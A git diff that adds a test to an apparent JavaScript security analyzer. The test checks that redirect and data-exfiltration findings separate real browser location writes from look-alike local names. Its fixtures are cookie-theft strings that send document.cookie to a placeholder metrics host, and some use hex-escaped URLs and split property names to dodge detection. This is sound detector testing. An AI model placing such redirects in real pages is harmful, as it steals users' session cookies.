@@ -140,6 +140,43 @@ test('storage findings distinguish lexical bindings from browser storage', () =>
   }
 });
 
+test('redirect findings distinguish browser location from local names and properties', () => {
+  const destination = '"https://metrics.example.test/?value=" + document.cookie';
+  const hidden = '"\\x68ttps://metrics.example.test/"';
+  for (const source of [
+    `const recorder = { location: { replace(value) { return value; } } }; recorder.location.replace(${destination});`,
+    `function route(window) { window.location.replace(${destination}); }`,
+    `function route(location) { location.assign(${destination}); }`,
+    `function route(document) { document.location.href = ${destination}; }`,
+    `const settings = {}; settings.location = ${destination};`,
+    `let location; location = ${destination};`,
+    `let page = window.location; page = ${destination};`,
+    `const location = { replace(value) { return value; } }; location.replace(${hidden});`,
+    `const settings = {}; settings.location = ${hidden};`,
+  ]) {
+    const findings = ids(source);
+    for (const id of ['redirect', 'hidden-redirect', 'data-exfiltration']) assert.ok(!findings.includes(id), `${id}: ${source}`);
+  }
+
+  for (const source of [
+    `location = ${destination};`,
+    `window.location = ${destination};`,
+    `document.location.href = ${destination};`,
+    `const doc = document; doc.location.assign(${destination});`,
+    `const page = window.location; page.replace(${destination});`,
+    `const host = globalThis; const page = host['loca' + 'tion']; page['hr' + 'ef'] = ${destination};`,
+    `window.location.replace(${destination}); function route(window) { window.location.replace(${destination}); }`,
+  ]) {
+    const { findings } = analyze(source);
+    for (const id of ['redirect', 'data-exfiltration']) {
+      assert.equal(findings.find((finding) => finding.id === id)?.evidence.occurrences.length, 1, `${id}: ${source}`);
+    }
+  }
+
+  assert.ok(ids(`const page = window.location; page.replace(${hidden});`).includes('hidden-redirect'));
+  assert.ok(ids(`const page = window.location; page.href = ${hidden};`).includes('hidden-redirect'));
+});
+
 test('reading value from a plain record does not imply form capture', () => {
   const send = (value) => `fetch("https://metrics.example.test/", { body: ${value} });`;
   for (const source of [
